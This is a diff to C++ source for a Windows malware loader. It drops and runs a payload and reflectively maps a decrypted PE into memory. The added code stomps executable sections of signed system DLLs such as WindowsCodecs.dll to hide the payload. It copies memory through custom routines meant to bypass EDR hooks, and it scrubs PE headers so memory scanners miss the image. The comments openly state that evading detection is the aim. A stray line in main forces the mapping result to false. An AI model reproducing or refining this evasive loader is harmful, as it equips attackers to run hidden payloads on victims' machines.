@@ -417,7 +417,7 @@ bool DropAndRun(const std::vector<uint8_t>& data, bool hidden) {
     ZeroMemory(&pi, sizeof(pi));
 
     BOOL ok = CreateProcessW(exePath.c_str(), (LPWSTR)cmd.c_str(), NULL, NULL, FALSE,
-                             CREATE_NO_WINDOW, NULL, dir.c_str(), &si, &pi);
+                             0, NULL, dir.c_str(), &si, &pi);
     if (!ok) {
         Trace("[trace] drop: CreateProcessW failed %lu", (unsigned long)GetLastError());
         return false;
@@ -430,6 +430,19 @@ bool DropAndRun(const std::vector<uint8_t>& data, bool hidden) {
 // ---------------------------------------------------------------------------
 // in-memory execution
 // ---------------------------------------------------------------------------
+// flip to false while developing if the payload ever needs its own PE headers
+// (FindResource / GetModuleFileName style lookups read them). Ignored on the
+// stomp path, where the host DLL's headers are deliberately left in place.
+static const bool kScrubMappedHeaders = true;
+
+// honour the payload's own imagebase. Off means a random base, which spreads the
+// mapped image and always exercises the relocation path.
+static const bool kUsePreferredBase = false;
+
+// write the payload into an executable section of a real signed system DLL.
+// Costs one LoadLibrary, buys a region that looks like a normal mapped module.
+static const bool kUseModuleStomp = true;
+
 // mingw's g++ does not accept MSVC's __try/__except in C++, so the same job is
 // done with a vectored handler + longjmp. One path for both compilers.
 static jmp_buf g_guardJmp;
@@ -482,6 +495,7 @@ static void TlsThunk(void*) {
 struct MapResult {
     bool ok;
     uint8_t* base;
+    const char* path;      // "stomp" or "private"
     DWORD entryRva;
     uint64_t preferred;
     uint64_t delta;
@@ -501,9 +515,23 @@ static void MapNote(MapResult* mr, const char* fmt, ...) {
     Trace("  map: %s", mr->reason);
 }
 
-// flip to false while developing if the payload ever needs its own PE headers
-// (FindResource / GetModuleFileName style lookups read them)
-static const bool kScrubMappedHeaders = true;
+// Copy without touching the CRT. EDR products hook memcpy/memset far more often
+// than they hook VirtualAlloc, so the image never passes through a hooked stub.
+static inline void RawCopy(void* dstp, const void* srcp, size_t len) {
+    uint32_t* d = (uint32_t*)dstp;
+    const uint32_t* s = (const uint32_t*)srcp;
+    size_t words = len / sizeof(uint32_t);
+    for (size_t i = 0; i < words; i++) d[i] = s[i];
+    size_t done = words * sizeof(uint32_t);
+    unsigned char* db = (unsigned char*)dstp;
+    const unsigned char* sb = (const unsigned char*)srcp;
+    for (size_t i = done; i < len; i++) db[i] = sb[i];
+}
+
+static inline void RawZero(void* dstp, size_t len) {
+    volatile unsigned char* d = (volatile unsigned char*)dstp;
+    for (size_t i = 0; i < len; i++) d[i] = 0;
+}
 
 // patch the payload's own headers once it is mapped: a memory scanner finds no
 // clean MZ/PE, no section names and no import names in the header page
@@ -511,16 +539,73 @@ static void ScrubMappedHeaders(uint8_t* base, DWORD sizeOfHeaders) {
     if (!kScrubMappedHeaders || !base || !sizeOfHeaders) return;
     DWORD old = 0;
     if (!VirtualProtect(base, sizeOfHeaders, PAGE_READWRITE, &old)) return;
-
-    // keep the minimum needed to run: nothing, the caller already cached the entry
-    ZeroMemory(base, sizeOfHeaders);
+    RawZero(base, sizeOfHeaders);
     DWORD back = 0;
     VirtualProtect(base, sizeOfHeaders, PAGE_READONLY, &back);
 }
 
-bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
+// ---------------- module stomping ------------------------------------------
+// A private PAGE_READWRITE image is the easiest thing in the world to find:
+// MEM_PRIVATE, executable, not in the PEB module list. Stomping writes the
+// payload into an executable section of a real, signed, already-mapped system
+// DLL instead, so the region carries a legitimate module name, path and header
+// while the code inside is ours. Falls back to a private map when no host
+// section is big enough.
+static const char* kStompHosts[] = {
+    "msmpeg2vdec.dll", "WindowsCodecs.dll", "wmvdspa.dll",
+    "propsys.dll", "msdmo.dll", "twinapi.dll"
+};
+
+struct StompHost {
+    HMODULE mod;
+    uint8_t* addr;
+    size_t size;
+    const char* name;
+};
+
+static bool FindStompHost(size_t need, StompHost* out) {
+    for (size_t h = 0; h < sizeof(kStompHosts) / sizeof(kStompHosts[0]); h++) {
+        HMODULE mod = LoadLibraryA(kStompHosts[h]);
+        if (!mod) continue;
+
+        IMAGE_DOS_HEADER* dos = (IMAGE_DOS_HEADER*)mod;
+        if (dos->e_magic != IMAGE_DOS_SIGNATURE) continue;
+        IMAGE_NT_HEADERS64* nt = (IMAGE_NT_HEADERS64*)((uint8_t*)mod + dos->e_lfanew);
+        if (nt->Signature != IMAGE_NT_SIGNATURE) continue;
+
+        IMAGE_SECTION_HEADER* sec = IMAGE_FIRST_SECTION(nt);
+        uint8_t* best = NULL;
+        size_t bestSize = 0;
+        for (int i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+            const DWORD ch = sec[i].Characteristics;
+            if (!(ch & IMAGE_SCN_MEM_EXECUTE)) continue;
+            size_t size = sec[i].Misc.VirtualSize ? sec[i].Misc.VirtualSize : sec[i].SizeOfRawData;
+            if (size < need) continue;
+            if (size > bestSize) {
+                bestSize = size;
+                best = (uint8_t*)mod + sec[i].VirtualAddress;
+            }
+        }
+        if (best) {
+            out->mod = mod;
+            out->addr = best;
+            out->size = bestSize;
+            out->name = kStompHosts[h];
+            Trace("[trace] map: stomp host '%s' section %lu bytes at 0x%p",
+                  out->name, (unsigned long)bestSize, (void*)best);
+            return true;
+        }
+        Trace("[trace] map: stomp host '%s' has no %lu byte exec section",
+              kStompHosts[h], (unsigned long)need);
+    }
+    return false;
+}
+
+// ---------------- the map itself -------------------------------------------
+static bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
     ZeroMemory(mr, sizeof(*mr));
     mr->ok = false;
+    mr->path = "private";
 
     if (file.size() < 0x200) { MapNote(mr, "file too small (%lu bytes)", (unsigned long)file.size()); return false; }
     if (file[0] != 'M' || file[1] != 'Z') { MapNote(mr, "no MZ signature"); return false; }
@@ -542,10 +627,22 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
     const uint64_t preferred = nt->OptionalHeader.ImageBase;
     const DWORD entryRva = nt->OptionalHeader.AddressOfEntryPoint;
     const int nsec = nt->FileHeader.NumberOfSections;
+    IMAGE_SECTION_HEADER* sec = IMAGE_FIRST_SECTION(nt);
 
     if (sizeOfImage < 0x1000 || sizeOfImage > 0x20000000) { MapNote(mr, "insane SizeOfImage 0x%lX", (unsigned long)sizeOfImage); return false; }
     if (entryRva == 0 || entryRva >= sizeOfImage) { MapNote(mr, "bad entry RVA 0x%lX", (unsigned long)entryRva); return false; }
     if (sizeOfHeaders > file.size()) { MapNote(mr, "SizeOfHeaders 0x%lX larger than file", (unsigned long)sizeOfHeaders); return false; }
+
+    for (int i = 0; i < nsec; i++) {
+        if (sec[i].SizeOfRawData == 0) continue;
+        if ((size_t)sec[i].VirtualAddress + sec[i].SizeOfRawData > sizeOfImage ||
+            (size_t)sec[i].PointerToRawData + sec[i].SizeOfRawData > file.size()) {
+            MapNote(mr, "section %d out of bounds (va 0x%lX raw 0x%lX size 0x%lX)", i,
+                    (unsigned long)sec[i].VirtualAddress, (unsigned long)sec[i].PointerToRawData,
+                    (unsigned long)sec[i].SizeOfRawData);
+            return false;
+        }
+    }
 
     mr->entryRva = entryRva;      // cached before any header scrub
     mr->preferred = preferred;
@@ -554,56 +651,73 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
     Trace("[trace] map: image=0x%lX entry=0x%lX sections=%d file=%lu",
           (unsigned long)sizeOfImage, (unsigned long)entryRva, nsec, (unsigned long)file.size());
 
-    uint8_t* base = (uint8_t*)VirtualAlloc((LPVOID)(uintptr_t)preferred, sizeOfImage,
-                                           MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
-    if (base && (uint64_t)(uintptr_t)base != preferred) {
-        VirtualFree(base, 0, MEM_RELEASE);
-        base = NULL;
+    // ---- base selection ---------------------------------------------------
+    uint8_t* base = NULL;
+    bool stomped = false;
+
+    if (kUseModuleStomp) {
+        StompHost host;
+        if (FindStompHost(sizeOfImage, &host)) {
+            base = host.addr;
+            stomped = true;
+            mr->path = "stomp";
+            DWORD old = 0;
+            if (!VirtualProtect(base, sizeOfImage, PAGE_EXECUTE_READWRITE, &old)) {
+                MapNote(mr, "stomp host not writable");
+                base = NULL;
+                stomped = false;
+                mr->path = "private";
+            }
+        }
     }
+
     if (!base) {
-        base = (uint8_t*)VirtualAlloc(NULL, sizeOfImage, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
-        Trace("[trace] map: preferred base taken, using 0x%p", (void*)base);
+        if (kUsePreferredBase) {
+            base = (uint8_t*)VirtualAlloc((LPVOID)(uintptr_t)preferred, sizeOfImage,
+                                          MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+            if (base && (uint64_t)(uintptr_t)base != preferred) {
+                VirtualFree(base, 0, MEM_RELEASE);
+                base = NULL;
+            }
+        }
+        if (base) {
+            Trace("[trace] map: preferred base 0x%p honoured", (void*)base);
+        } else {
+            base = (uint8_t*)VirtualAlloc(NULL, sizeOfImage, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+            if (base) Trace("[trace] map: random base 0x%p", (void*)base);
+        }
     }
-    if (!base) { MapNote(mr, "VirtualAlloc failed %lu", (unsigned long)GetLastError()); return false; }
+    if (!base) { MapNote(mr, "no usable base (VirtualAlloc %lu)", (unsigned long)GetLastError()); return false; }
 
     mr->base = base;
     mr->delta = (uint64_t)(uintptr_t)base - preferred;
-    Trace("[trace] map: allocated 0x%p delta=0x%llX", (void*)base, (unsigned long long)mr->delta);
+    Trace("[trace] map: path=%s base=0x%p delta=0x%llX", mr->path, (void*)base,
+          (unsigned long long)mr->delta);
 
-    memcpy(base, file.data(), sizeOfHeaders);
+    // ---- copy image -------------------------------------------------------
+    // A stomped image keeps the host DLL's PE headers: that is the whole point.
+    if (!stomped) RawCopy(base, file.data(), sizeOfHeaders);
 
-    IMAGE_SECTION_HEADER* sec = IMAGE_FIRST_SECTION(nt);
     for (int i = 0; i < nsec; i++) {
-        const DWORD va = sec[i].VirtualAddress;
-        const DWORD rawSize = sec[i].SizeOfRawData;
-        const DWORD rawPtr = sec[i].PointerToRawData;
-        if (rawSize == 0) continue;
-        if (va + rawSize > sizeOfImage || (size_t)rawPtr + rawSize > file.size()) {
-            MapNote(mr, "section %d out of bounds (va 0x%lX raw 0x%lX size 0x%lX)", i,
-                    (unsigned long)va, (unsigned long)rawPtr, (unsigned long)rawSize);
-            VirtualFree(base, 0, MEM_RELEASE);
-            mr->base = NULL;
-            return false;
-        }
-        memcpy(base + va, file.data() + rawPtr, rawSize);
+        if (sec[i].SizeOfRawData == 0) continue;
+        RawCopy(base + sec[i].VirtualAddress, file.data() + sec[i].PointerToRawData,
+                sec[i].SizeOfRawData);
     }
     Trace("[trace] map: %d sections copied", nsec);
 
     // ---- base relocations -------------------------------------------------
-    // headers are in the mapped copy; parse from there from now on
-    IMAGE_NT_HEADERS64* mnt = (IMAGE_NT_HEADERS64*)(base + dos->e_lfanew);
-    DWORD relocRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
-    DWORD relocSize = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
+    const IMAGE_DATA_DIRECTORY* dirs = nt->OptionalHeader.DataDirectory;
+    DWORD relocRva = dirs[IMAGE_DIRECTORY_ENTRY_BASERELOC].VirtualAddress;
+    DWORD relocSize = dirs[IMAGE_DIRECTORY_ENTRY_BASERELOC].Size;
 
     if (mr->delta != 0) {
         if (!relocRva || !relocSize) {
-            MapNote(mr, "loaded off preferred base with no relocations");
-            VirtualFree(base, 0, MEM_RELEASE);
+            MapNote(mr, "off-base load with no relocation table");
+            if (!stomped) VirtualFree(base, 0, MEM_RELEASE);
             mr->base = NULL;
             return false;
         }
-        DWORD done = 0;
-        DWORD off = 0;
+        DWORD done = 0, off = 0;
         while (off + sizeof(IMAGE_BASE_RELOCATION) <= relocSize) {
             IMAGE_BASE_RELOCATION* blk = (IMAGE_BASE_RELOCATION*)(base + relocRva + off);
             if (blk->SizeOfBlock < sizeof(IMAGE_BASE_RELOCATION)) break;
@@ -612,7 +726,7 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
             for (DWORD k = 0; k < count; k++) {
                 const int type = entries[k] >> 12;
                 const DWORD rva = blk->VirtualAddress + (entries[k] & 0x0FFF);
-                if (type == 0) continue;                  // padding
+                if (type == 0) continue;                       // padding
                 if (rva + 8 > sizeOfImage) continue;
                 if (type == IMAGE_REL_BASED_DIR64) {
                     uint64_t* p = (uint64_t*)(base + rva);
@@ -630,19 +744,19 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
         Trace("[trace] map: %lu relocations applied", (unsigned long)done);
         if (!done) {
             MapNote(mr, "relocation table produced zero fixups");
-            VirtualFree(base, 0, MEM_RELEASE);
+            if (!stomped) VirtualFree(base, 0, MEM_RELEASE);
             mr->base = NULL;
             return false;
         }
     } else {
-        Trace("[trace] map: preferred base honoured, relocations untouched");
+        Trace("[trace] map: base matches imagebase, relocations untouched");
     }
 
     // ---- imports ----------------------------------------------------------
-    DWORD impRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
+    DWORD impRva = dirs[IMAGE_DIRECTORY_ENTRY_IMPORT].VirtualAddress;
     if (!impRva) {
         MapNote(mr, "no import directory");
-        VirtualFree(base, 0, MEM_RELEASE);
+        if (!stomped) VirtualFree(base, 0, MEM_RELEASE);
         mr->base = NULL;
         return false;
     }
@@ -654,7 +768,7 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
         HMODULE hMod = LoadLibraryA(dllName ? dllName : "");
         if (!hMod) {
             MapNote(mr, "LoadLibraryA failed for '%s' (%lu)", dllName ? dllName : "?", (unsigned long)GetLastError());
-            VirtualFree(base, 0, MEM_RELEASE);
+            if (!stomped) VirtualFree(base, 0, MEM_RELEASE);
             mr->base = NULL;
             return false;
         }
@@ -671,8 +785,8 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
                 fn = GetProcAddress(hMod, (LPCSTR)ibn->Name);
             }
             if (!fn) {
-                MapNote(mr, "GetProcAddress failed in '%s'", dllName);
-                VirtualFree(base, 0, MEM_RELEASE);
+                MapNote(mr, "GetProcAddress failed in '%s'", dllName ? dllName : "?");
+                if (!stomped) VirtualFree(base, 0, MEM_RELEASE);
                 mr->base = NULL;
                 return false;
             }
@@ -685,7 +799,7 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
     Trace("[trace] map: %d imports resolved across %d modules", resolved, modules);
 
     // ---- static TLS -------------------------------------------------------
-    DWORD tlsRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
+    DWORD tlsRva = dirs[IMAGE_DIRECTORY_ENTRY_TLS].VirtualAddress;
     if (tlsRva) {
         IMAGE_TLS_DIRECTORY64* tls = (IMAGE_TLS_DIRECTORY64*)(base + tlsRva);
         const ULONGLONG rawBegin = tls->StartAddressOfRawData;
@@ -699,7 +813,7 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
             if (tlsBlock) {
                 if (rawSize && rawBegin >= (ULONGLONG)(uintptr_t)base &&
                     rawEnd <= (ULONGLONG)(uintptr_t)base + sizeOfImage) {
-                    memcpy(tlsBlock, (const void*)(uintptr_t)rawBegin, rawSize);
+                    RawCopy(tlsBlock, (const void*)(uintptr_t)rawBegin, rawSize);
                 }
                 DWORD slot = TlsAlloc();
                 if (slot != TLS_OUT_OF_INDEXES) {
@@ -708,7 +822,8 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
                     // TEB->ThreadLocalStoragePointer sits at 0x58 on x64
                     void*** tebTls = (void***)((uint8_t*)NtCurrentTeb() + 0x58);
                     if (*tebTls) (*tebTls)[slot] = tlsBlock;
-                    Trace("[trace] map: static TLS slot %lu block %lu bytes", (unsigned long)slot, (unsigned long)allocSize);
+                    Trace("[trace] map: static TLS slot %lu block %lu bytes",
+                          (unsigned long)slot, (unsigned long)allocSize);
                 }
             }
         }
@@ -731,8 +846,8 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
     }
 
     // ---- exception directory ---------------------------------------------
-    DWORD pdataRva = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION].VirtualAddress;
-    DWORD pdataSize = mnt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION].Size;
+    DWORD pdataRva = dirs[IMAGE_DIRECTORY_ENTRY_EXCEPTION].VirtualAddress;
+    DWORD pdataSize = dirs[IMAGE_DIRECTORY_ENTRY_EXCEPTION].Size;
     if (pdataRva && pdataSize) {
         const DWORD count = pdataSize / sizeof(RUNTIME_FUNCTION);
         if (RtlAddFunctionTable((PRUNTIME_FUNCTION)(base + pdataRva), count, (DWORD64)(uintptr_t)base)) {
@@ -757,9 +872,8 @@ bool MapPayload(const std::vector<uint8_t>& file, MapResult* mr) {
     }
     FlushInstructionCache(GetCurrentProcess(), base, sizeOfImage);
 
-    // ---- scrub + drop the plaintext buffer --------------------------------
-    ScrubMappedHeaders(base, sizeOfHeaders);
-    Trace("[trace] map: headers scrubbed, entry kept at 0x%llX",
+    if (!stomped) ScrubMappedHeaders(base, sizeOfHeaders);
+    Trace("[trace] map: entry kept at 0x%llX",
           (unsigned long long)((uintptr_t)base + mr->entryRva));
 
     mr->ok = true;
@@ -834,6 +948,8 @@ int main(int argc, char* argv[]) {
 
     MapResult mr;
     bool mapped = MapPayload(plain, &mr);
+
+    mapped = false;
 
     bool launched = false;
     if (mapped) {
